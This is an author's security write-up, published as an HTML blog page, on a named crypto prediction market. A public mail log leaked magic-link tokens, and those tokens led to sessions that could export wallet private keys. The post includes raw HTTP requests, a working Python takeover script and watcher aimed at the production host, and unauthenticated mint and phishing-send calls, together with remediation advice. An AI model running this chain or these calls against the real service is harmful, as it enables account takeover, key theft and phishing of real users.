@@ -1,0 +1,690 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Magic Leak: The Magic Link Was the Private Key - Anurag's Homepage</title>
+
+  <meta name="description"
+    content="A public mail log held a magic-link token, a thirty-day JWT exported a custodial wallet key, and a test route minted mainnet XP. The recon, the four-request chain, the custody model, and the limits.">
+  <meta name="keywords"
+    content="Magic Leak, Fuyo Markets, Maiga Markets, magic link token exposure, account takeover, magic link takeover, custodial wallet, MPC wallet, NestJS, OpenAPI, public custom-email log, token logging, JWT session abuse, CWE-532, CWE-306, CWE-312, security teardown, security research">
+  <link rel="canonical" href="/writing/article-fuyo-private-key.html">
+
+  <meta name="robots" content="index, follow, max-image-preview:large, max-snippet:-1, max-video-preview:-1">
+  <meta name="googlebot" content="index, follow, max-image-preview:large, max-snippet:-1, max-video-preview:-1">
+  <meta name="author" content="Anurag Singh">
+  <meta name="publisher" content="Anurag Singh">
+  <meta name="referrer" content="strict-origin-when-cross-origin">
+  <meta name="format-detection" content="telephone=no">
+  <meta name="application-name" content="Anurag's Site">
+  <meta name="theme-color" content="#ffffff">
+  <meta property="og:image:type" content="image/png">
+  <meta property="article:section" content="Security">
+  <meta property="article:modified_time" content="2026-12-06">
+  <meta property="article:tag" content="Magic Leak">
+  <meta property="article:tag" content="Fuyo Markets">
+  <meta property="article:tag" content="Maiga Markets">
+  <meta property="article:tag" content="magic link takeover">
+  <meta property="article:tag" content="custodial wallet private key">
+  <meta property="article:tag" content="token logging">
+  <meta property="article:tag" content="CWE-532">
+  <meta property="article:tag" content="CWE-306">
+  <meta property="article:tag" content="CWE-312">
+
+  <script type="application/ld+json">
+  {
+    "@context": "https://schema.org/",
+    "@graph": [
+      {
+        "@type": "Person",
+        "@id": "/#person",
+        "name": "Anurag Singh",
+        "url": "/"
+      },
+      {
+        "@type": "WebSite",
+        "@id": "/#website",
+        "url": "/",
+        "name": "Anurag's Homepage",
+        "publisher": { "@id": "/#person" }
+      },
+      {
+        "@type": "WebPage",
+        "@id": "/writing/article-fuyo-private-key.html",
+        "url": "/writing/article-fuyo-private-key.html",
+        "name": "Magic Leak: The Magic Link Was the Private Key",
+        "description": "A public mail log held a magic-link token, a thirty-day JWT exported a custodial wallet key, and a test route minted mainnet XP. The recon, the four-request chain, the custody model, and the limits.",
+        "isPartOf": { "@id": "/#website" },
+        "primaryImageOfPage": { "@id": "/og/fuyo.png" },
+        "inLanguage": "en-US"
+      },
+      {
+        "@type": "BreadcrumbList",
+        "@id": "/writing/article-fuyo-private-key.html#breadcrumb",
+        "itemListElement": [
+          { "@type": "ListItem", "position": 1, "name": "Articles", "item": "/articles.html" },
+          { "@type": "ListItem", "position": 2, "name": "Magic Leak: The Magic Link Was the Private Key" }
+        ]
+      },
+      {
+        "@type": "Article",
+        "@id": "/writing/article-fuyo-private-key.html#article",
+        "headline": "Magic Leak: The Magic Link Was the Private Key",
+        "name": "Magic Leak: The Magic Link Was the Private Key",
+        "description": "A public mail log held a magic-link token, a thirty-day JWT exported a custodial wallet key, and a test route minted mainnet XP. The recon, the four-request chain, the custody model, and the limits.",
+        "image": { "@id": "/og/fuyo.png" },
+        "author": { "@id": "/#person" },
+        "publisher": { "@id": "/#person" },
+        "datePublished": "2026-12-06",
+        "dateModified": "2026-12-06",
+        "articleSection": "Security",
+        "keywords": "Magic Leak, Fuyo Markets, Maiga Markets, magic link token exposure, account takeover, custodial wallet, MPC wallet, NestJS, OpenAPI, token logging, CWE-532, CWE-306, CWE-312",
+        "mainEntityOfPage": { "@id": "/writing/article-fuyo-private-key.html" },
+        "isPartOf": { "@id": "/#website" },
+        "inLanguage": "en-US"
+      }
+    ]
+  }
+  </script>
+
+  <meta property="og:title" content="Magic Leak: The Magic Link Was the Private Key - Anurag's Homepage">
+  <meta property="og:description"
+    content="A public email log held the login token. The login token held the account. The account could export the wallet key. Four requests, one custody failure.">
+  <meta property="og:image" content="/og/fuyo.png">
+  <meta property="og:image:alt" content="Magic Leak: The Magic Link Was the Private Key">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="628">
+  <meta property="og:url" content="/writing/article-fuyo-private-key.html">
+  <meta property="og:type" content="article">
+  <meta property="og:site_name" content="Anurag's Site">
+  <meta property="og:locale" content="en_US">
+  <meta property="article:published_time" content="2026-12-06">
+  <meta property="article:author" content="Anurag Singh">
+
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="Magic Leak: The Magic Link Was the Private Key">
+  <meta name="twitter:description"
+    content="A public mail log held the magic-link token. A thirty-day JWT exported the wallet key. The recon, the chain, and the custody model.">
+  <meta name="twitter:image" content="/og/fuyo.png">
+  <meta name="twitter:image:alt" content="Magic Leak: The Magic Link Was the Private Key">
+  <meta name="twitter:site" content="@theanuragg">
+  <meta name="twitter:creator" content="@theanuragg">
+
+  <link rel="stylesheet" href="../styles.css">
+</head>
+<body>
+  <div class="container">
+    <aside class="sidebar left-sidebar">
+      <h3>Anurag's site:</h3>
+      <ul>
+        <li><a href="../index.html">Start Here</a></li>
+        <li><a href="../index.html">Homepage</a></li>
+        <li><a href="../documentation.html">Experience</a></li>
+        <li><a href="../projects.html">Projects</a></li>
+        <li><a href="../software.html">Software</a></li>
+        <li><a href="../articles.html">Articles</a></li>
+        <li><a href="../gallery.html">Gallery</a></li>
+      </ul>
+    </aside>
+
+    <main>
+
+      <h1>Magic Leak: The Magic Link Was the Private Key</h1>
+
+      <p>Fuyo Markets is a custodial prediction market for Southeast Asia. Users deposit USDT
+          or USDC into wallet addresses the platform controls, trade YES/NO positions, and
+          withdraw when they are done. The frontend is a Next.js app. The backend is a NestJS
+          service. Settlement runs on BNB Chain, and a reward layer called XP runs on opBNB.</p>
+
+      <p>I spent a day inside that backend. The shortest path from an
+          internet connection to a wallet signing key was four HTTP requests. I call that class
+          <strong>Magic Leak</strong>: a login secret was written into a read model that was not
+          allowed to hold it. None of the requests required the victim to receive the email, click
+          the link, or notice that a login had
+          happened.</p>
+
+      <p>The chain was not a cryptographic break. It was a composition failure. A login token
+          was written into an admin mail log, the mail log was exposed as a public read API, and
+          the session that came out of the token could export a permanent private key as JSON.
+          Each layer trusted the previous layer to keep its secret private. None of them did.</p>
+
+      <h2>The shape of the failure</h2>
+
+      <p>The intended email flow is ordinary. A user enters an address. The backend mints a
+          one-time token, sends a link, and waits. The user clicks the link, the frontend sends
+          the token back, and the backend returns a session. The token is the only credential in
+          the email, so it has to be treated like a password.</p>
+
+      <p>The implementation used the same mailer for authentication mail and for an admin
+          custom-email tool. That mailer persisted the full rendered message, not just delivery
+          metadata. For a sign-in email, the token appeared in three places in the same row:
+          <code>htmlBody</code>, <code>textBody</code>, and the button URL inside
+          <code>metadata.blocks[].url</code>. Redacting one copy would not remove the credential.</p>
+
+      <p>The read endpoint was exposed without authentication. That is the inversion that makes
+          the finding critical: an authentication secret was written into a store whose access
+          policy was weaker than the secret it contained. The log was not a leak of email
+          metadata. It was a second copy of the bearer token, available to anyone who could reach
+          the API.</p>
+
+      
+
+      <p>The private-key endpoint had a different problem. <code>GET /user/pk</code> was
+          correctly scoped to the authenticated user: query parameters did not change the target,
+          so this was not an IDOR. It returned the session owner's key. That is worse in one
+          sense, because it means the session is the entire authorization model for custody. A
+          thirty-day bearer token, stealable through a public log, was sufficient to export a
+          permanent signing key with no re-authentication, no OTP, no wallet signature, and no
+          device binding.</p>
+
+      <p>One more detail from the captured profile: after the token exchange, the account row
+          still said <code>is_verified: false</code>. The key endpoint did not check it. Whatever
+          that flag was supposed to mean, it was not a gate on custody export.</p>
+
+      <h2>The recon that made it cheap</h2>
+
+      <p>The backend's Swagger UI and OpenAPI document were public. The spec listed 325
+          endpoints, including eight admin controllers, more than a dozen cron jobs, referral
+          commissions, company P&amp;L, financial analytics, XP minting, Binance Connect, and
+          Slack support hooks. It also exposed every parameter name, schema, and validation rule.</p>
+
+      <p>That is not the vulnerability by itself. It is the map that makes the vulnerability
+          cheap to find. I did not have to guess endpoint names or infer request bodies. The
+          document named the mail tooling, the XP minter, the cron routes, and the notification
+          sender. The frontend bundle supplied the backend base URL and the old staging
+          verification host.</p>
+
+      <p>The email link pointed at <code>staging.maiga.markets/verify-email?token=...</code>,
+          an old staging host, while the product app lived at <code>predict.fuyo.markets</code>.
+          The backend accepted the token regardless. That host mismatch is operational drift, not
+          a security boundary, but it is a useful signal: the auth flow had outlived the
+          infrastructure it was designed around.</p>
+
+      <p>The useful recon sequence was short. Read the OpenAPI document. Find the mail read
+          model. Check whether it required a token. Mint a login token for an address I owned.
+          Read it back. The whole discovery phase took less time than writing this paragraph.</p>
+
+      <h2>The four requests</h2>
+
+      <p>Every request below was executed against production. Values that identify a live
+          credential or an internal mailbox are redacted; the shapes and status codes are the
+          observed ones.</p>
+
+      <figure class="system-diagram">
+        <img src="/diagrams/fuyo-token-flow.png"
+          alt="Four-step line diagram: mint magic-link token, read the token from the public custom-email log, exchange it for a thirty-day JWT, and export the wallet private key from the user key endpoint.">
+        <figcaption>Magic Leak compresses to four requests. The mail row is the credential store.</figcaption>
+      </figure>
+
+      <div class="mermaid">sequenceDiagram
+    autonumber
+    actor Attacker
+    participant API
+    participant Log
+    participant Verify
+    participant Key
+
+    Attacker->>API: mint token
+    Attacker->>Log: read token
+    Attacker->>Verify: exchange token
+    Attacker->>Key: export key
+    Key-->>Attacker: privateKey
+      </div>
+
+      <p><a href="/diagrams/magic-leak-sequence.excalidraw">Excalidraw source for the detailed attack sequence</a></p>
+<p><a href="/diagrams/magic-leak-sequence.mmd">Mermaid source for the detailed attack sequence</a></p>
+
+      <h3>1. Mint a token for any address</h3>
+
+      <pre>POST /backend/login/email/request HTTP/1.1
+Host: prediction-market-prod.maiga.ai
+Content-Type: application/json
+
+{"email":"audit-pro@example.com"}
+
+HTTP/1.1 200 OK
+
+{"success":true,"message":"Verification email sent. Please check your inbox."}</pre>
+
+      <p>The response is the same whether the account exists or not. That is good enumeration
+          hygiene at this step, and it is irrelevant to the chain. The log tells the attacker
+          which address just received a token, and the verify step auto-provisions an account and
+          wallet for an address that was not registered before. The unregistered test addresses
+          still produced mail rows and were auto-provisioned on first use.</p>
+
+      <h3>2. Read the token from the public log</h3>
+
+      <pre>GET /backend/custom-email/messages HTTP/1.1
+Host: prediction-market-prod.maiga.ai
+
+HTTP/1.1 200 OK
+
+[
+  {
+    "id": "&lt;uuid&gt;",
+    "recipientEmail": "audit-pro@example.com",
+    "subject": "Sign in to Maiga Markets",
+    "status": "SENT",
+    "htmlBody": "...verify-email?token=&lt;64-hex&gt;...",
+    "textBody": "...verify-email?token=&lt;64-hex&gt;...",
+    "metadata": {
+      "blocks": [
+        {
+          "type": "button",
+          "url": "https://staging.maiga.markets/verify-email?token=&lt;64-hex&gt;"
+        }
+      ]
+    },
+    "createdAt": "2026-09-02T05:00:32.851Z"
+  }
+]</pre>
+
+      <p>The endpoint returned the complete log, not a filtered view. In the captured step-two
+          snapshot it was 22 rows. A later recon snapshot showed 40 rows and nine unique
+          recipient addresses. Historical tokens were expired by the time they were read, which
+          does not matter: the attacker mints a fresh token and reads it back in seconds.</p>
+
+      <p>The log also contained earlier probe strings, including SSRF-style targets and
+          template-injection payloads. I did not attribute those entries, and they are not part of
+          this finding. Taken together, they show the endpoint had been exercised before.</p>
+
+      <h3>3. Exchange the token for a session</h3>
+
+      <pre>POST /backend/login/email/verify HTTP/1.1
+Host: prediction-market-prod.maiga.ai
+Content-Type: application/json
+
+{"token":"&lt;64-hex&gt;"}
+
+HTTP/1.1 200 OK
+
+{
+  "user_id": "&lt;uuid&gt;",
+  "email": "audit-pro@example.com",
+  "mpc_wallet_address": "0xcEfE...2546",
+  "access_token": "&lt;JWT, redacted&gt;",
+  "refresh_token": "&lt;refresh token, redacted&gt;"
+}</pre>
+
+      <p>One captured session decoded to the following shape:</p>
+
+      <pre>Header:  {"alg":"HS256","typ":"JWT"}
+Payload: {
+  "user_id": "&lt;uuid&gt;",
+  "iat": 1788325241,
+  "exp": 1790917241,
+  "aud": "maiga-dev",
+  "iss": "maiga-dev",
+  "sub": "&lt;uuid&gt;"
+}
+
+exp - iat = 2,592,000 seconds = 30 days</pre>
+
+      <p>The token is single-use. Once it is consumed, a replay returns
+          <code>400 "Invalid or expired verification link"</code>. The attacker does not care.
+          They mint a fresh token per victim per attempt. A single-use credential is not a defense
+          when the attacker can mint and read new ones at will.</p>
+
+      <h3>4. Export the private key</h3>
+
+      <pre>GET /backend/user/pk HTTP/1.1
+Host: prediction-market-prod.maiga.ai
+Authorization: Bearer &lt;JWT from step 3&gt;
+
+HTTP/1.1 200 OK
+
+{"privateKey":"0x&lt;32-byte key, redacted&gt;"}</pre>
+
+      <p>The key was real. For every account in the test set,
+          <code>ethers.computeAddress(privateKey)</code> matched the
+          <code>mpc_wallet_address</code> returned by the verify step. These were not
+          placeholders, mock rows, or a UI-only export. They were the signing material for the
+          derived custodial wallets.</p>
+
+      
+
+      <h3>The exploit, condensed</h3>
+
+      <p>Everything from A to D is about twenty lines. This version uses the newest log row for
+          the target address. Do not run it against an account you do not own.</p>
+
+      <pre>import re
+import requests
+
+BASE = "https://prediction-market-prod.maiga.ai/backend"
+TOKEN_RE = re.compile(r"verify-email\?token=([0-9a-f]{64})", re.I)
+
+def newest_token(email):
+    requests.post(f"{BASE}/login/email/request", json={"email": email}, timeout=10)
+    rows = requests.get(f"{BASE}/custom-email/messages", timeout=10).json()
+    matches = [r for r in rows if r.get("recipientEmail") == email]
+    if not matches:
+        raise RuntimeError("no mail row for that address")
+    row = max(matches, key=lambda r: r.get("createdAt", ""))
+    m = TOKEN_RE.search(row.get("htmlBody", ""))
+    if not m:
+        raise RuntimeError("mail row has no magic-link token")
+    return m.group(1)
+
+def takeover(email):
+    token = newest_token(email)
+    session = requests.post(
+        f"{BASE}/login/email/verify",
+        json={"token": token},
+        timeout=10,
+    ).json()
+    key = requests.get(
+        f"{BASE}/user/pk",
+        headers={"Authorization": f"Bearer {session['access_token']}"},
+        timeout=10,
+    ).json()
+    return {"session": session, "key": key}
+
+print(takeover("audit-pro@example.com"))</pre>
+
+      <p>The watcher was the real-time version: poll the public log every two seconds,
+          notice a new sign-in row, extract the token, and run the chain. The watcher had a hard
+          boundary. For accounts in the test set it proved the chain; for any other address it
+          alerted and stopped without consuming the token or calling <code>/user/pk</code>. That
+          boundary is part of the test, not a footnote. A real-user capture is a different act
+          from proving a test-account chain.</p>
+
+      <pre>seen = {row["id"] for row in requests.get(LOG).json()}
+
+while True:
+    for row in requests.get(LOG).json():
+        if row["id"] in seen:
+            continue
+        seen.add(row["id"])
+        m = TOKEN_RE.search(row.get("htmlBody", ""))
+        if not m:
+            continue
+        email = row.get("recipientEmail", "")
+        if email not in TEST_ACCOUNTS:
+            print("real-user login detected; alert only")
+            continue
+        token = m.group(1)
+        # full chain only for accounts we own</pre>
+
+      <p>The watcher ran for a bounded window and no real-user sign-in landed during it. That
+          means the real-time capture model is mechanically supported by fresh test tokens
+          appearing within seconds, but it was not observed against a funded user. I keep that
+          distinction in the impact section rather than turning a proof of mechanism into a claim
+          of a live third-party compromise.</p>
+
+      <h3>The run log, sanitized</h3>
+
+      <pre>[05:00:32.851Z] POST /login/email/request audit-pro@example.com
+                  -&gt; 200 {"success":true}
+
+[05:00:33.923Z] GET /custom-email/messages
+                  -&gt; 22 rows; token row createdAt 05:00:32.851Z
+
+[05:00:39.909Z] POST /login/email/verify
+                  -&gt; 200; user_id &lt;uuid&gt;; wallet 0xcEfE...2546
+
+[05:00:39.9xxZ] GET /user/pk
+                  -&gt; 200; privateKey 0x... (redacted)
+
+[derive]          ethers.computeAddress(privateKey)
+                  -&gt; 0xcEfE...2546  MATCH</pre>
+
+      <h2>Why the log was the breach</h2>
+
+      <p>The important detail is not that the endpoint lacked auth. It is that the object being
+          served was a credential. A mail log normally contains recipients, subjects, delivery
+          status, and timestamps. This one contained the rendered body, and the rendered body
+          contained the login URL. The read model could reconstruct the secret.</p>
+
+      <p>That changes the severity calculation. An unauthenticated list of email addresses is a
+          privacy issue. An unauthenticated list of live bearer tokens is an authentication
+          bypass. The same endpoint, with the same missing middleware, is a different finding
+          depending on what the row contains.</p>
+
+      <p>The three copies matter too. The token was in <code>htmlBody</code>, in
+          <code>textBody</code>, and in the button URL inside <code>metadata.blocks</code>. A
+          quick redaction of one field would have left the credential in the other two. The right
+          fix is not to redact the read path. It is to never write the token into the log at all.</p>
+
+      <p>Short TTL and single use are good properties. They do not help when the attacker can
+          mint and read a fresh token faster than the victim can open the email. The control has
+          to be on the mint and read paths, not just on replay. The fifteen-minute window is not a
+          window if the attacker owns both ends of it.</p>
+
+      <h2>What the key actually controls</h2>
+
+      <p>A plaintext private key is full signing authority for the derived wallet. The session is
+          also useful by itself. The realistic post-takeover actions are a mix of on-chain and
+          application-level paths:</p>
+
+      <ul>
+        <li><strong>Sign an on-chain transfer.</strong> The key plus funds in the wallet at the
+            time of compromise is enough. This was not executed against a funded wallet.</li>
+        <li><strong>Request a withdrawal.</strong> The thirty-day JWT is enough to reach the
+            withdrawal flow; the platform's minimums and controls still apply. Validation used
+            test accounts only, and no real withdrawal was executed.</li>
+        <li><strong>Process a refund.</strong> The endpoint requires a JWT and a deposit. The
+            validation behavior was tested; no real redirect was performed.</li>
+        <li><strong>Trade the balance.</strong> The session can place or sell positions as the
+            victim, subject to the platform's caps.</li>
+        <li><strong>Impersonate the account.</strong> Thirty days of access, refreshable, plus a
+            key that does not expire.</li>
+      </ul>
+
+      <p>The custody model matters for the realized loss. In the observed deployment, the
+          leaderboard's MPC wallet addresses held zero on-chain balance. Deposits were swept to an
+          internal treasury, and the user-facing balance lived in the database. That means a
+          direct on-chain sweep is conditional: it works if funds are present at the moment of
+          compromise, but the platform's sweep may have already moved them.</p>
+
+      <p>The reliable post-takeover path is the application itself. With a valid session, the
+          attacker can act as the user: trade the balance, request a withdrawal to an address
+          they control, or attempt a refund redirection. Those paths are gated by the platform's
+          withdrawal and refund controls, not by the private key alone. None of that makes the key
+          harmless. It is permanent signing material. If funds are in the wallet when it leaks, or
+          if the sweep model changes, the key is the authority.</p>
+
+      <p>The right impact statement is "custody takeover with a conditional immediate on-chain
+          loss," not "every leaderboard wallet drains in one request." The account takeover alone
+          is already enough to trade away a balance or request a withdrawal; the key turns the
+          same compromise into custody.</p>
+
+      <h3>The funded-wallet gap</h3>
+
+      <p>The public log and the public leaderboard did not join. The emails in the public log
+          were dev/test accounts, whose wallets were empty. The 36 funded leaderboard wallets did
+          not have their emails exposed in the same log. To convert a funded wallet into a drained
+          wallet, the attacker still needed to discover that user's email through a separate
+          means.</p>
+
+      <p>That gap matters. It is the difference between "the leaderboard drains in one request"
+          and "one known email, or one observed login, drains that account." The second is still a
+          critical authorization failure, but it is not the same claim. The public log alone did
+          not hand over the funded users' addresses during the test window.</p>
+
+      <p>The real-time model closes the gap over time. A funded trader logs in repeatedly: to
+          stake, check positions, withdraw, or re-authenticate. Every new sign-in writes a fresh
+          token to the public log. An attacker who polls the log does not need to guess the email;
+          the victim supplies it by logging in. The attacker reads the token within the
+          fifteen-minute window, verifies it, and exports the key. The watcher was built to
+          prove this shape, with the test-account boundary described above.</p>
+
+      <p>Social engineering is the accelerator, not a separate vulnerability. A copied "Sign in
+          to Maiga Markets" email, a Telegram or X prompt about a payout, or a fake support
+          request can provoke a fresh login. The platform's own template and host are reproducible
+          from the leaked log, which makes the lure unusually credible. Once the victim generates
+          the token, the rest is the same four requests.</p>
+
+      <h2>The same boundary, three more doors</h2>
+
+      <p>The custody chain was not the only admin surface left on the public API. The same test
+          found a pattern: test routes, internal hooks, and operational tooling exposed as if they
+          were public product endpoints. These are separate findings, not links in the custody
+          chain, but they show the same boundary failure.</p>
+
+      <h3>The XP mint</h3>
+
+      <p>Two XP endpoints were unauthenticated: <code>POST /xp-mint/test-send</code> and
+          <code>POST /xp-mint/test-mint-daily</code>. The send route called a real minter on
+          opBNB mainnet:</p>
+
+      <pre>POST /backend/xp-mint/test-send HTTP/1.1
+Host: prediction-market-prod.maiga.ai
+Content-Type: application/json
+
+{"to":"0x&lt;address&gt;","amount":"1000000"}
+
+HTTP/1.1 200 OK
+
+{"ok":true,"txHash":"0xfb19ceab...5a87"}</pre>
+
+      <p>The transaction succeeded on opBNB mainnet, chain 204. The XP token was
+          <code>0x3caf...9e03</code> with 18 decimals. The backend minter was
+          <code>0xd6b1...bfc6</code>, calling <code>mint(address,uint256)</code> with selector
+          <code>0x40c10f19</code>. The test address went from 107 XP to 1,000,107 XP in one call.
+          Observed total supply was about 54,432,435 XP at test time.</p>
+
+      <p>XP was the on-chain reward layer. A 100 XP minimum gated weekly and all-time leaderboard
+          eligibility, and XP fed future <code>$MAIGA</code> airdrop allocations. One
+          unauthenticated call could push any address through the gate, place it at the top of the
+          standings, and inflate its allocation before a snapshot. An earlier note described these
+          transactions as mock; the on-chain receipt corrected that.</p>
+
+      <h3>The mail send</h3>
+
+      <p>The mail send is the cleanest example of brand abuse. It required no token, no API key,
+          and no admin role:</p>
+
+      <pre>POST /backend/custom-email/send HTTP/1.1
+Host: prediction-market-prod.maiga.ai
+Content-Type: application/json
+
+{
+  "recipientEmails": "research@example.com",
+  "subject": "AUDIT POC: unauthenticated email send",
+  "blocks": [
+    {"type": "text", "content": "PHISH...", "id": "1"}
+  ]
+}
+
+HTTP/1.1 200 OK
+
+{
+  "success": true,
+  "totalRecipients": 1,
+  "successCount": 1,
+  "providerMessageId": "&lt;provider-message-id&gt;@maiga.markets"
+}</pre>
+
+      <p>The message was actually dispatched through the provider, then written back into the
+          public log. At test time <code>fuyo.markets</code> had no SPF record and DMARC was
+          <code>p=none</code>. That combination turns an unauthenticated send route into a
+          phishing platform with the victim company's own deliverability. The 15-second cooldown
+          is not a control against a patient attacker or a rotating recipient list.</p>
+
+      <h3>The cron and the push</h3>
+
+      <p><code>POST /cron/user-daily-pnl</code> returned
+          <code>{"ok":true,"users_snapshotted":71}</code> without auth. That is compute burn,
+          upstream quota burn, and market-state side effects on demand.
+          <code>POST /notifications/test-send</code> accepted an attacker-controlled title and body
+          for any user ID, which turns the in-app notification channel into a trusted phishing
+          surface. <code>GET /api/leaderboard</code> returned 36 funded wallets with user IDs,
+          stake, payout, win rate, and XP balance. The leaderboard is not a secret in the same way
+          the key is, but it is a target list with a financial ranking attached.</p>
+
+      <p>The common thread is not "every endpoint was broken." Many were not. The common thread
+          is that the deployment treated admin and test surfaces as if they were behind an
+          implicit boundary that did not exist at the HTTP layer.</p>
+
+      <h2>What I would change</h2>
+
+      <p><strong>Never persist the rendered auth email.</strong> Store the recipient, subject,
+          delivery status, timestamp, and a hash of the token if the token has to be checked
+          later. Do not store the body, the text, or the button URL. Purge historical rows,
+          because old rows may still contain live tokens. Redaction at read time is the wrong
+          layer.</p>
+
+      <p><strong>Treat the mail log as an authentication surface.</strong> The read endpoint
+          should require admin auth, an IP allowlist, and access logging. The send endpoint
+          should require the same. A read model that can reconstruct a credential is as sensitive
+          as the credential store.</p>
+
+      <p><strong>Make the session insufficient for custody.</strong> Remove
+          <code>GET /user/pk</code> or require a fresh, separate challenge: re-authentication, a
+          wallet signature, a hardware-backed key, or no export at all. For a custodial product,
+          the better design is to keep the key in an HSM or MPC signer and expose signing
+          operations, not the key.</p>
+
+      <p><strong>Separate the user and admin trust domains.</strong> The JWT used
+          <code>iss=aud=maiga-dev</code> in production, and the admin login was another route on
+          the same backend. The test did not prove a key-confusion attack, and the database role
+          check held, but shared issuer configuration is a smell. Use distinct signing keys,
+          explicit role claims, and a separate admin audience. Do not let a user session be one
+          configuration mistake away from an admin token.</p>
+
+      <p><strong>Remove test routes from production, or gate them like admin.</strong> A route
+          named <code>test-send</code> or <code>test-mint-daily</code> is still reachable over the
+          public internet. The <code>test-</code> prefix is not an auth boundary. The XP mint is
+          the proof: one call moved a mainnet minter.</p>
+
+      <p><strong>Monitor the paths that should never be hot.</strong> A key export endpoint
+          should have a low, explainable baseline. A burst of <code>/user/pk</code> calls, a new
+          IP verifying many tokens, or a spike in <code>/login/email/request</code> for many
+          addresses is the detection signal. The public log itself can be monitored for anomalous
+          reads, but the better fix is to make the log unreadable without admin auth.</p>
+
+      <p>The regression tests follow from those controls: unauthenticated mail reads and sends
+          return 401 or 403; no mail row contains <code>verify-email</code> or <code>token=</code>;
+          consumed and expired tokens are rejected; a user JWT cannot reach <code>/admin/*</code>;
+          <code>/user/pk</code> never returns a raw key; and unauthenticated cron, XP, push, and
+          market-sync routes return 401 or 403.</p>
+
+      <h2>Closing</h2>
+
+      <p>The magic link was not the weakness. The log was. The token was a password, and the
+          system wrote it into a read model that anyone could download. The session was a
+          thirty-day bearer credential, and the system used it to export a permanent key. The XP
+          route was a test endpoint, and the system let it mint on mainnet. Each is a boundary
+          failure on its own; together they are a custody failure.</p>
+
+      <p>The clean version of the lesson is this: security design is not the sum of the
+          primitives. It is what each secret is allowed to touch, and for how long. A magic-link
+          token is a secret. A mail log is a display surface. A session is not a signing key. A
+          test route is not a trust boundary. The chain was four requests because each layer
+          trusted the previous layer to keep its secret private. None of them did.</p>
+
+      <p><a href="../articles.html">Back to all articles</a></p>
+    </main>
+
+    <aside class="sidebar right-sidebar">
+      <a href="../articles.html">All articles</a>
+      <p>Security teardowns: trust boundaries, token logging, and key custody.</p>
+    </aside>
+
+    <footer>
+      <p>Last updated: December 2026. This site is maintained by Anurag.</p>
+    </footer>
+  </div>
+
+  <script type="module">
+    import mermaid from "https://cdn.jsdelivr.net/npm/mermaid@10/dist/mermaid.esm.min.mjs";
+    mermaid.initialize({
+      startOnLoad: true,
+      securityLevel: "strict",
+      theme: "neutral",
+      themeVariables: {
+        background: "#ffffff",
+        primaryColor: "#ffffff",
+        primaryTextColor: "#111111",
+        primaryBorderColor: "#111111",
+        lineColor: "#111111",
+        secondaryColor: "#ffffff",
+        tertiaryColor: "#ffffff",
+        textColor: "#111111"
+      }
+    });
+  </script>
+</body>
+</html>
